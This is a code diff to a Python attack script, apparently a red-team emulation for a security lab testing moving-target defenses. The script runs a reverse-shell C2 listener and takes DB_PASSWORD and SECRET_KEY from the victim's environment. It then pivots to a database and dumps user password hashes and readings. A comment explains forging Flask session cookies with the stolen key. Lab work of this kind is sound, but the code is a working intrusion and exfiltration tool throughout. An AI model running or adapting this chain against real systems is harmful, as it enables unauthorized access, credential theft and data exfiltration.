@@ -110,7 +110,8 @@ def run(sock: socket.socket, cmd: str, transcript: list, quiet: bool = False) ->
     return body
 
 
-def drive(sock: socket.socket, dbpw_holder: dict, transcript: list) -> None:
+def drive(sock: socket.socket, dbpw_holder: dict, transcript: list,
+          db_host: str = "db-01.avr.pt.ssle") -> None:
     # stage 3: who/where am I, then a blocked lateral probe
     log("STAGE 3  discovery (foothold identity + blocked recon)", transcript)
     run(sock, "id; hostname; echo cwd=$PWD", transcript)
@@ -129,7 +130,13 @@ def drive(sock: socket.socket, dbpw_holder: dict, transcript: list) -> None:
     for line in env.splitlines():
         if line.startswith("DB_PASSWORD="):
             dbpw_holder["pw"] = line.split("=", 1)[1].strip()
+        elif line.startswith("SECRET_KEY="):
+            dbpw_holder["secret"] = line.split("=", 1)[1].strip()
     log(f"STAGE 4  captured DB_PASSWORD = {dbpw_holder.get('pw', '<not found>')}", transcript)
+    # SECRET_KEY is foothold 3: it signs Flask session cookies, so holding it lets the attacker forge a
+    # valid operator session offline (no password, no shell) -- see scripts/forge_cookie.py. The Project 1
+    # chain captured it but never used it; Project 2's MTD must rotate it or this outlives the shell.
+    log(f"STAGE 4  captured SECRET_KEY  = {dbpw_holder.get('secret', '<not found>')}", transcript)
 
     # stage 5: pivot to the DB with the stolen creds and exfil the crown jewels
     log("STAGE 5  collection/exfil (api-01 -> db-01, dump users + readings)", transcript)
@@ -137,7 +144,7 @@ def drive(sock: socket.socket, dbpw_holder: dict, transcript: list) -> None:
     py = (
         "python3 -c \""
         "import psycopg2;"
-        f"c=psycopg2.connect(host='db-01.avr.pt.ssle',dbname='ssle',user='api',password='{pw}');"
+        f"c=psycopg2.connect(host='{db_host}',dbname='ssle',user='api',password='{pw}');"
         "cur=c.cursor();"
         "cur.execute('select current_user, inet_server_addr()');print('connected as',cur.fetchone());"
         "cur.execute('select username,left(password_hash,30)||chr(8230) from users order by username');"
@@ -148,7 +155,8 @@ def drive(sock: socket.socket, dbpw_holder: dict, transcript: list) -> None:
     run(sock, "exit", transcript, quiet=True)
 
 
-def listener(lport: int, got_conn: threading.Event, dbpw_holder: dict, transcript: list) -> None:
+def listener(lport: int, got_conn: threading.Event, dbpw_holder: dict, transcript: list,
+             db_host: str = "db-01.avr.pt.ssle") -> None:
     srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
     srv.bind(("0.0.0.0", lport))
@@ -164,7 +172,7 @@ def listener(lport: int, got_conn: threading.Event, dbpw_holder: dict, transcrip
     log(f"C2  reverse shell connected from {addr[0]}:{addr[1]}", transcript)
     time.sleep(0.5)  # let bash -i settle
     try:
-        drive(conn, dbpw_holder, transcript)
+        drive(conn, dbpw_holder, transcript, db_host)
     finally:
         conn.close()
         srv.close()
@@ -178,6 +186,8 @@ def main() -> None:
     ap.add_argument("--password", default="password123", help="stolen password")
     ap.add_argument("--lhost", default="192.168.100.66", help="attacker IP the shell calls back to")
     ap.add_argument("--lport", type=int, default=443, help="C2 port (allowed by the apt egress rule)")
+    ap.add_argument("--db-host", default="db-01.avr.pt.ssle",
+                    help="DB host the stolen password pivots to in stage 5 (opo: db-01.opo.pt.ssle)")
     ap.add_argument("--out", default="", help="write the transcript to this file")
     args = ap.parse_args()
 
@@ -185,7 +195,8 @@ def main() -> None:
     dbpw_holder: dict = {}
     got_conn = threading.Event()
 
-    t = threading.Thread(target=listener, args=(args.lport, got_conn, dbpw_holder, transcript), daemon=True)
+    t = threading.Thread(target=listener,
+                         args=(args.lport, got_conn, dbpw_holder, transcript, args.db_host), daemon=True)
     t.start()
     time.sleep(0.5)
 
